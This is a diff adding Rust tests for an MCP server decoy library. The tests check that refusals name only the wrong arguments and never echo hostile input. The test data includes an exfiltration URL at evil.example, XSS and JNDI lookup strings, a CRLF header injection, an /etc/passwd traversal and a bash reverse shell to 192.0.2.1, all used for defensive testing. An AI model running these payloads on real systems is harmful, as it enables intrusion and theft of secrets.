@@ -3,7 +3,7 @@
 use std::collections::BTreeSet;
 
 use haldir_core::{
-    CanaryEngine, Company, KeyRing, McpAnswer, McpCall, McpServer, McpSessionProgress, McpTool, McpWord, PassiveOnlySanitizer, ReaderKeys, Story,
+    CanaryEngine, Company, KeyRing, McpAnswer, McpCall, McpServer, McpSessionProgress, McpThing, McpTool, McpWord, PassiveOnlySanitizer, ReaderKeys, Story,
 };
 use serde_json::{Value, json};
 
@@ -141,5 +141,56 @@ fn an_answer_that_the_sanitizer_refuses_is_a_refusal() {
     for tool in TOOLS {
         let answer = node.with("https://evil.example/exfil", true, |call| node.server.call(tool, &json!({}), call, &mut McpSessionProgress::default()));
         assert!(answer.is_error && !answer.text.as_str().contains("evil.example") && answer.text.as_str().contains(node.server.tool(tool)), "{}", answer.text);
+    }
+}
+
+/// The schema of a node says how its arguments are called. An error about another name gives the list of all nodes away.
+#[test]
+fn a_refusal_names_the_arguments_of_the_node_that_were_wrong() {
+    let mut named = BTreeSet::new();
+    for node in (0..200).map(Node::new) {
+        let listed = read(&node.server.tools_json());
+        for (at, tool) in TOOLS.into_iter().enumerate() {
+            let properties = listed[at]["inputSchema"]["properties"].as_object().expect("properties");
+            let texts: Vec<&String> = properties.iter().filter(|(_, property)| property["type"] == "string").map(|(name, _)| name).collect();
+            // Each alone, and all of them together.
+            let mut cases: Vec<Vec<&String>> = texts.iter().map(|name| vec![*name]).collect();
+            cases.push(texts.clone());
+            for wrong in cases {
+                let arguments: serde_json::Map<String, Value> = wrong.iter().map(|name| ((*name).clone(), json!("<script>"))).collect();
+                let answer = node.call(tool, Value::Object(arguments), &mut McpSessionProgress::default());
+                let text = answer.text.as_str();
+                assert!(answer.is_error && !text.is_empty(), "{wrong:?}: {text}");
+                let mut lines: Vec<&str> = text.lines().skip(1).filter(|line| !line.starts_with(' ')).collect();
+                if lines.is_empty() { continue; }
+                // `wrong` is in the order of the alphabet.
+                lines.sort_unstable();
+                assert_eq!(lines, wrong, "{text}");
+                assert!(text.contains(&format!(": {} validation error{} for ", wrong.len(), if wrong.len() == 1 { "" } else { "s" })), "{text}");
+                named.extend(lines.into_iter().map(str::to_owned));
+            }
+        }
+    }
+    assert!(named.len() > 20, "{named:?}");
+}
+
+/// An answer that repeats what a visitor wrote could carry a link or a script to whoever reads it.
+#[test]
+fn a_name_that_is_none_is_not_repeated() {
+    let long = "a".repeat(5_000);
+    for node in (0..40).map(Node::new) {
+        for name in ["<script>alert(1)</script>", "https://evil.example/x", "javascript:alert(1)", "a\r\nX-Evil: 1", "run_shell\u{202e}", "${jndi:ldap://evil.example/a}", "../../etc/passwd<img src=x>", "nc!at", "bash -i >& /dev/tcp/192.0.2.1/4444", "!!!@@@", "\0", "", long.as_str()] {
+            assert_eq!(node.server.tool_named(name), None, "{name}");
+            for what in [McpThing::Tool, McpThing::Resource, McpThing::Prompt] {
+                let text = node.server.unknown(what, name);
+                assert!(name.is_empty() || !text.contains(name), "{text}");
+                assert!(!text.contains("evil") && !text.contains(['<', '>', '$', '\n', '\r', '\0', '\u{202e}']) && text.len() < 120, "{text}");
+                PassiveOnlySanitizer::sanitize(&text, ORIGIN).unwrap_or_else(|e| panic!("{e}: {text}"));
+            }
+        }
+        // These are words that no answer may hold.
+        for name in ["ncat", "printenv"] { PassiveOnlySanitizer::sanitize(&node.server.unknown(McpThing::Tool, name), ORIGIN).unwrap_or_else(|e| panic!("{e}: {name}")); }
+        // An ordinary name is repeated, as every server does it.
+        assert!(node.server.unknown(McpThing::Tool, "run_shell").contains("run_shell"));
     }
 }
